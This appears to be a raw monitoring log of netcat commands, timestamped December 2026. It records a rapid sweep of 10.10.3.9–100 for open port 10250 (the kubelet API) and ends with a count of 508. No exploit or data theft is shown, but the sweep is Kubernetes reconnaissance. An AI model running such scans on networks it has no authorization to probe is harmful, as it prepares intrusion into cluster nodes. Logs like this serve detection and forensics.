+2026-12-06T19:13:03.136Z | nc -z -w1 10.10.3.11 10250 | L 2284048
+2026-12-06T19:13:03.138Z | timeout 1 nc -z -w1 10.10.3.10 10250 | L 2284036
+2026-12-06T19:13:03.141Z | timeout 1 nc -z -w1 10.10.3.9 10250 | L 2284030
+2026-12-06T19:13:03.143Z | nc -z -w1 10.10.3.10 10250 | L 2284024
+2026-12-06T19:13:03.143Z | timeout 1 nc -z -w1 10.10.3.12 10250 | L 2284012
+2026-12-06T19:13:03.146Z | nc -z -w1 10.10.3.12 10250 | L 2284000
+2026-12-06T19:13:03.146Z | nc -z -w1 10.10.3.9 10250 | L 2283994
+2026-12-06T19:13:03.147Z | timeout 1 nc -z -w1 10.10.3.14 10250 | L 2283988
+2026-12-06T19:13:03.148Z | nc -z -w1 10.10.3.14 10250 | L 2283982
+2026-12-06T19:13:03.150Z | timeout 1 nc -z -w1 10.10.3.13 10250 | L 2283970
+2026-12-06T19:13:03.153Z | nc -z -w1 10.10.3.13 10250 | L 2283964
+2026-12-06T19:13:03.154Z | timeout 1 nc -z -w1 10.10.3.15 10250 | L 2283952
+2026-12-06T19:13:03.155Z | nc -z -w1 10.10.3.15 10250 | L 2283940
+2026-12-06T19:13:03.157Z | timeout 1 nc -z -w1 10.10.3.17 10250 | L 2283934
+2026-12-06T19:13:03.159Z | timeout 1 nc -z -w1 10.10.3.16 10250 | L 2283928
+2026-12-06T19:13:03.160Z | nc -z -w1 10.10.3.16 10250 | L 2283922
+2026-12-06T19:13:03.161Z | nc -z -w1 10.10.3.17 10250 | L 2283916
+2026-12-06T19:13:03.162Z | timeout 1 nc -z -w1 10.10.3.18 10250 | L 2283898
+2026-12-06T19:13:03.163Z | nc -z -w1 10.10.3.18 10250 | L 2283892
+2026-12-06T19:13:03.166Z | timeout 1 nc -z -w1 10.10.3.19 10250 | L 2283886
+2026-12-06T19:13:03.167Z | nc -z -w1 10.10.3.19 10250 | L 2283874
+2026-12-06T19:13:03.170Z | timeout 1 nc -z -w1 10.10.3.20 10250 | L 2283868
+2026-12-06T19:13:03.172Z | nc -z -w1 10.10.3.20 10250 | L 2283850
+2026-12-06T19:13:03.173Z | timeout 1 nc -z -w1 10.10.3.21 10250 | L 2283844
+2026-12-06T19:13:03.175Z | timeout 1 nc -z -w1 10.10.3.22 10250 | L 2283832
+2026-12-06T19:13:03.177Z | nc -z -w1 10.10.3.21 10250 | L 2283820
+2026-12-06T19:13:03.177Z | nc -z -w1 10.10.3.22 10250 | L 2283808
+2026-12-06T19:13:03.177Z | timeout 1 nc -z -w1 10.10.3.23 10250 | L 2283826
+2026-12-06T19:13:03.179Z | timeout 1 nc -z -w1 10.10.3.24 10250 | L 2283802
+2026-12-06T19:13:03.181Z | nc -z -w1 10.10.3.24 10250 | L 2283796
+2026-12-06T19:13:03.182Z | nc -z -w1 10.10.3.23 10250 | L 2283790
+2026-12-06T19:13:03.185Z | timeout 1 nc -z -w1 10.10.3.25 10250 | L 2283766
+2026-12-06T19:13:03.185Z | timeout 1 nc -z -w1 10.10.3.26 10250 | L 2283772
+2026-12-06T19:13:03.186Z | nc -z -w1 10.10.3.26 10250 | L 2283760
+2026-12-06T19:13:03.186Z | timeout 1 nc -z -w1 10.10.3.27 10250 | L 2283754
+2026-12-06T19:13:03.187Z | nc -z -w1 10.10.3.25 10250 | L 2283742
+2026-12-06T19:13:03.188Z | nc -z -w1 10.10.3.27 10250 | L 2283736
+2026-12-06T19:13:03.193Z | timeout 1 nc -z -w1 10.10.3.28 10250 | L 2283706
+2026-12-06T19:13:03.193Z | timeout 1 nc -z -w1 10.10.3.29 10250 | L 2283712
+2026-12-06T19:13:03.194Z | nc -z -w1 10.10.3.28 10250 | L 2283700
+2026-12-06T19:13:03.198Z | nc -z -w1 10.10.3.29 10250 | L 2283694
+2026-12-06T19:13:03.200Z | timeout 1 nc -z -w1 10.10.3.31 10250 | L 2283682
+2026-12-06T19:13:03.202Z | timeout 1 nc -z -w1 10.10.3.30 10250 | L 2283664
+2026-12-06T19:13:03.202Z | timeout 1 nc -z -w1 10.10.3.32 10250 | L 2283676
+2026-12-06T19:13:03.204Z | nc -z -w1 10.10.3.32 10250 | L 2283652
+2026-12-06T19:13:03.208Z | nc -z -w1 10.10.3.31 10250 | L 2283634
+2026-12-06T19:13:03.209Z | timeout 1 nc -z -w1 10.10.3.34 10250 | L 2283628
+2026-12-06T19:13:03.210Z | timeout 1 nc -z -w1 10.10.3.36 10250 | L 2283616
+2026-12-06T19:13:03.211Z | nc -z -w1 10.10.3.30 10250 | L 2283610
+2026-12-06T19:13:03.212Z | nc -z -w1 10.10.3.34 10250 | L 2283592
+2026-12-06T19:13:03.214Z | nc -z -w1 10.10.3.36 10250 | L 2283580
+2026-12-06T19:13:03.214Z | timeout 1 nc -z -w1 10.10.3.33 10250 | L 2283586
+2026-12-06T19:13:03.216Z | timeout 1 nc -z -w1 10.10.3.35 10250 | L 2283574
+2026-12-06T19:13:03.216Z | timeout 1 nc -z -w1 10.10.3.37 10250 | L 2283568
+2026-12-06T19:13:03.219Z | nc -z -w1 10.10.3.37 10250 | L 2283556
+2026-12-06T19:13:03.220Z | timeout 1 nc -z -w1 10.10.3.40 10250 | L 2283544
+2026-12-06T19:13:03.221Z | nc -z -w1 10.10.3.33 10250 | L 2283532
+2026-12-06T19:13:03.221Z | nc -z -w1 10.10.3.40 10250 | L 2283538
+2026-12-06T19:13:03.224Z | timeout 1 nc -z -w1 10.10.3.39 10250 | L 2283520
+2026-12-06T19:13:03.225Z | nc -z -w1 10.10.3.35 10250 | L 2283508
+2026-12-06T19:13:03.225Z | timeout 1 nc -z -w1 10.10.3.38 10250 | L 2283514
+2026-12-06T19:13:03.227Z | timeout 1 nc -z -w1 10.10.3.42 10250 | L 2283496
+2026-12-06T19:13:03.229Z | timeout 1 nc -z -w1 10.10.3.41 10250 | L 2283484
+2026-12-06T19:13:03.230Z | timeout 1 nc -z -w1 10.10.3.43 10250 | L 2283478
+2026-12-06T19:13:03.232Z | nc -z -w1 10.10.3.38 10250 | L 2283466
+2026-12-06T19:13:03.232Z | nc -z -w1 10.10.3.43 10250 | L 2283472
+2026-12-06T19:13:03.233Z | nc -z -w1 10.10.3.39 10250 | L 2283460
+2026-12-06T19:13:03.234Z | nc -z -w1 10.10.3.42 10250 | L 2283448
+2026-12-06T19:13:03.238Z | nc -z -w1 10.10.3.41 10250 | L 2283436
+2026-12-06T19:13:03.240Z | timeout 1 nc -z -w1 10.10.3.45 10250 | L 2283430
+2026-12-06T19:13:03.243Z | timeout 1 nc -z -w1 10.10.3.44 10250 | L 2283424
+2026-12-06T19:13:03.244Z | nc -z -w1 10.10.3.45 10250 | L 2283418
+2026-12-06T19:13:03.247Z | timeout 1 nc -z -w1 10.10.3.46 10250 | L 2283400
+2026-12-06T19:13:03.249Z | nc -z -w1 10.10.3.44 10250 | L 2283382
+2026-12-06T19:13:03.249Z | timeout 1 nc -z -w1 10.10.3.47 10250 | L 2283388
+2026-12-06T19:13:03.251Z | nc -z -w1 10.10.3.47 10250 | L 2283376
+2026-12-06T19:13:03.254Z | nc -z -w1 10.10.3.46 10250 | L 2283364
+2026-12-06T19:13:03.254Z | timeout 1 nc -z -w1 10.10.3.48 10250 | L 2283358
+2026-12-06T19:13:03.255Z | timeout 1 nc -z -w1 10.10.3.49 10250 | L 2283346
+2026-12-06T19:13:03.258Z | nc -z -w1 10.10.3.49 10250 | L 2283334
+2026-12-06T19:13:03.259Z | timeout 1 nc -z -w1 10.10.3.50 10250 | L 2283316
+2026-12-06T19:13:03.259Z | timeout 1 nc -z -w1 10.10.3.51 10250 | L 2283322
+2026-12-06T19:13:03.262Z | timeout 1 nc -z -w1 10.10.3.52 10250 | L 2283304
+2026-12-06T19:13:03.263Z | nc -z -w1 10.10.3.52 10250 | L 2283298
+2026-12-06T19:13:03.265Z | timeout 1 nc -z -w1 10.10.3.53 10250 | L 2283292
+2026-12-06T19:13:03.266Z | nc -z -w1 10.10.3.50 10250 | L 2283274
+2026-12-06T19:13:03.266Z | nc -z -w1 10.10.3.51 10250 | L 2283286
+2026-12-06T19:13:03.266Z | nc -z -w1 10.10.3.53 10250 | L 2283280
+2026-12-06T19:13:03.270Z | nc -z -w1 10.10.3.48 10250 | L 2283262
+2026-12-06T19:13:03.274Z | timeout 1 nc -z -w1 10.10.3.55 10250 | L 2283238
+2026-12-06T19:13:03.276Z | nc -z -w1 10.10.3.55 10250 | L 2283232
+2026-12-06T19:13:03.276Z | timeout 1 nc -z -w1 10.10.3.56 10250 | L 2283226
+2026-12-06T19:13:03.278Z | timeout 1 nc -z -w1 10.10.3.57 10250 | L 2283208
+2026-12-06T19:13:03.280Z | timeout 1 nc -z -w1 10.10.3.58 10250 | L 2283202
+2026-12-06T19:13:03.281Z | nc -z -w1 10.10.3.56 10250 | L 2283190
+2026-12-06T19:13:03.281Z | nc -z -w1 10.10.3.58 10250 | L 2283196
+2026-12-06T19:13:03.283Z | timeout 1 nc -z -w1 10.10.3.59 10250 | L 2283184
+2026-12-06T19:13:03.284Z | nc -z -w1 10.10.3.59 10250 | L 2283178
+2026-12-06T19:13:03.284Z | timeout 1 nc -z -w1 10.10.3.54 10250 | L 2283172
+2026-12-06T19:13:03.286Z | nc -z -w1 10.10.3.57 10250 | L 2283160
+2026-12-06T19:13:03.288Z | timeout 1 nc -z -w1 10.10.3.60 10250 | L 2283154
+2026-12-06T19:13:03.289Z | nc -z -w1 10.10.3.54 10250 | L 2283148
+2026-12-06T19:13:03.292Z | timeout 1 nc -z -w1 10.10.3.62 10250 | L 2283124
+2026-12-06T19:13:03.293Z | timeout 1 nc -z -w1 10.10.3.61 10250 | L 2283118
+2026-12-06T19:13:03.294Z | nc -z -w1 10.10.3.62 10250 | L 2283112
+2026-12-06T19:13:03.295Z | nc -z -w1 10.10.3.60 10250 | L 2283106
+2026-12-06T19:13:03.296Z | timeout 1 nc -z -w1 10.10.3.63 10250 | L 2283100
+2026-12-06T19:13:03.299Z | nc -z -w1 10.10.3.61 10250 | L 2283088
+2026-12-06T19:13:03.300Z | nc -z -w1 10.10.3.63 10250 | L 2283082
+2026-12-06T19:13:03.301Z | timeout 1 nc -z -w1 10.10.3.64 10250 | L 2283076
+2026-12-06T19:13:03.302Z | nc -z -w1 10.10.3.64 10250 | L 2283064
+2026-12-06T19:13:03.304Z | timeout 1 nc -z -w1 10.10.3.65 10250 | L 2283058
+2026-12-06T19:13:03.305Z | nc -z -w1 10.10.3.65 10250 | L 2283046
+2026-12-06T19:13:03.306Z | timeout 1 nc -z -w1 10.10.3.66 10250 | L 2283040
+2026-12-06T19:13:03.309Z | nc -z -w1 10.10.3.66 10250 | L 2283034
+2026-12-06T19:13:04.102Z | timeout 1 nc -z -w1 10.10.3.67 10250 | L 2283022
+2026-12-06T19:13:04.105Z | nc -z -w1 10.10.3.67 10250 | L 2283010
+2026-12-06T19:13:04.106Z | timeout 1 nc -z -w1 10.10.3.68 10250 | L 2283004
+2026-12-06T19:13:04.107Z | nc -z -w1 10.10.3.68 10250 | L 2282998
+2026-12-06T19:13:04.110Z | timeout 1 nc -z -w1 10.10.3.69 10250 | L 2282992
+2026-12-06T19:13:04.111Z | nc -z -w1 10.10.3.69 10250 | L 2282980
+2026-12-06T19:13:04.115Z | timeout 1 nc -z -w1 10.10.3.70 10250 | L 2282968
+2026-12-06T19:13:04.117Z | nc -z -w1 10.10.3.70 10250 | L 2282962
+2026-12-06T19:13:04.124Z | timeout 1 nc -z -w1 10.10.3.71 10250 | L 2282950
+2026-12-06T19:13:04.126Z | nc -z -w1 10.10.3.71 10250 | L 2282938
+2026-12-06T19:13:04.127Z | timeout 1 nc -z -w1 10.10.3.72 10250 | L 2282932
+2026-12-06T19:13:04.128Z | nc -z -w1 10.10.3.72 10250 | L 2282926
+2026-12-06T19:13:04.131Z | timeout 1 nc -z -w1 10.10.3.73 10250 | L 2282914
+2026-12-06T19:13:04.132Z | nc -z -w1 10.10.3.73 10250 | L 2282908
+2026-12-06T19:13:04.133Z | timeout 1 nc -z -w1 10.10.3.74 10250 | L 2282896
+2026-12-06T19:13:04.134Z | nc -z -w1 10.10.3.74 10250 | L 2282890
+2026-12-06T19:13:04.145Z | timeout 1 nc -z -w1 10.10.3.75 10250 | L 2282878
+2026-12-06T19:13:04.146Z | nc -z -w1 10.10.3.75 10250 | L 2282872
+2026-12-06T19:13:04.147Z | timeout 1 nc -z -w1 10.10.3.76 10250 | L 2282866
+2026-12-06T19:13:04.148Z | nc -z -w1 10.10.3.76 10250 | L 2282854
+2026-12-06T19:13:04.150Z | timeout 1 nc -z -w1 10.10.3.77 10250 | L 2282848
+2026-12-06T19:13:04.151Z | nc -z -w1 10.10.3.77 10250 | L 2282836
+2026-12-06T19:13:04.153Z | timeout 1 nc -z -w1 10.10.3.78 10250 | L 2282830
+2026-12-06T19:13:04.155Z | nc -z -w1 10.10.3.78 10250 | L 2282818
+2026-12-06T19:13:04.157Z | timeout 1 nc -z -w1 10.10.3.79 10250 | L 2282806
+2026-12-06T19:13:04.158Z | nc -z -w1 10.10.3.79 10250 | L 2282800
+2026-12-06T19:13:04.160Z | timeout 1 nc -z -w1 10.10.3.80 10250 | L 2282788
+2026-12-06T19:13:04.161Z | nc -z -w1 10.10.3.80 10250 | L 2282782
+2026-12-06T19:13:04.163Z | timeout 1 nc -z -w1 10.10.3.81 10250 | L 2282770
+2026-12-06T19:13:04.164Z | nc -z -w1 10.10.3.81 10250 | L 2282764
+2026-12-06T19:13:04.166Z | timeout 1 nc -z -w1 10.10.3.82 10250 | L 2282752
+2026-12-06T19:13:04.167Z | nc -z -w1 10.10.3.82 10250 | L 2282746
+2026-12-06T19:13:04.170Z | nc -z -w1 10.10.3.83 10250 | L 2282734
+2026-12-06T19:13:04.170Z | timeout 1 nc -z -w1 10.10.3.83 10250 | L 2282728
+2026-12-06T19:13:04.175Z | timeout 1 nc -z -w1 10.10.3.84 10250 | L 2282716
+2026-12-06T19:13:04.177Z | nc -z -w1 10.10.3.84 10250 | L 2282710
+2026-12-06T19:13:04.180Z | timeout 1 nc -z -w1 10.10.3.85 10250 | L 2282698
+2026-12-06T19:13:04.183Z | nc -z -w1 10.10.3.85 10250 | L 2282686
+2026-12-06T19:13:04.183Z | timeout 1 nc -z -w1 10.10.3.86 10250 | L 2282680
+2026-12-06T19:13:04.185Z | nc -z -w1 10.10.3.86 10250 | L 2282668
+2026-12-06T19:13:04.186Z | timeout 1 nc -z -w1 10.10.3.87 10250 | L 2282662
+2026-12-06T19:13:04.188Z | nc -z -w1 10.10.3.87 10250 | L 2282650
+2026-12-06T19:13:04.190Z | timeout 1 nc -z -w1 10.10.3.88 10250 | L 2282644
+2026-12-06T19:13:04.193Z | nc -z -w1 10.10.3.88 10250 | L 2282632
+2026-12-06T19:13:04.193Z | timeout 1 nc -z -w1 10.10.3.89 10250 | L 2282626
+2026-12-06T19:13:04.194Z | nc -z -w1 10.10.3.89 10250 | L 2282614
+2026-12-06T19:13:04.195Z | timeout 1 nc -z -w1 10.10.3.91 10250 | L 2282602
+2026-12-06T19:13:04.196Z | nc -z -w1 10.10.3.91 10250 | L 2282596
+2026-12-06T19:13:04.197Z | timeout 1 nc -z -w1 10.10.3.90 10250 | L 2282590
+2026-12-06T19:13:04.198Z | nc -z -w1 10.10.3.90 10250 | L 2282584
+2026-12-06T19:13:04.202Z | timeout 1 nc -z -w1 10.10.3.92 10250 | L 2282578
+2026-12-06T19:13:04.204Z | nc -z -w1 10.10.3.92 10250 | L 2282560
+2026-12-06T19:13:04.205Z | timeout 1 nc -z -w1 10.10.3.93 10250 | L 2282554
+2026-12-06T19:13:04.208Z | nc -z -w1 10.10.3.93 10250 | L 2282536
+2026-12-06T19:13:04.210Z | timeout 1 nc -z -w1 10.10.3.94 10250 | L 2282524
+2026-12-06T19:13:04.211Z | timeout 1 nc -z -w1 10.10.3.95 10250 | L 2282518
+2026-12-06T19:13:04.212Z | timeout 1 nc -z -w1 10.10.3.96 10250 | L 2282512
+2026-12-06T19:13:04.213Z | nc -z -w1 10.10.3.94 10250 | L 2282506
+2026-12-06T19:13:04.214Z | nc -z -w1 10.10.3.95 10250 | L 2282500
+2026-12-06T19:13:04.216Z | nc -z -w1 10.10.3.96 10250 | L 2282494
+2026-12-06T19:13:04.219Z | timeout 1 nc -z -w1 10.10.3.97 10250 | L 2282482
+2026-12-06T19:13:04.220Z | nc -z -w1 10.10.3.97 10250 | L 2282476
+2026-12-06T19:13:04.222Z | timeout 1 nc -z -w1 10.10.3.98 10250 | L 2282464
+2026-12-06T19:13:04.223Z | nc -z -w1 10.10.3.98 10250 | L 2282458
+2026-12-06T19:13:04.230Z | timeout 1 nc -z -w1 10.10.3.99 10250 | L 2282446
+2026-12-06T19:13:04.233Z | timeout 1 nc -z -w1 10.10.3.100 10250 | L 2282434
+2026-12-06T19:13:04.234Z | nc -z -w1 10.10.3.100 10250 | L 2282428
+2026-12-06T19:13:04.235Z | nc -z -w1 10.10.3.99 10250 | L 2282416
+count: 508
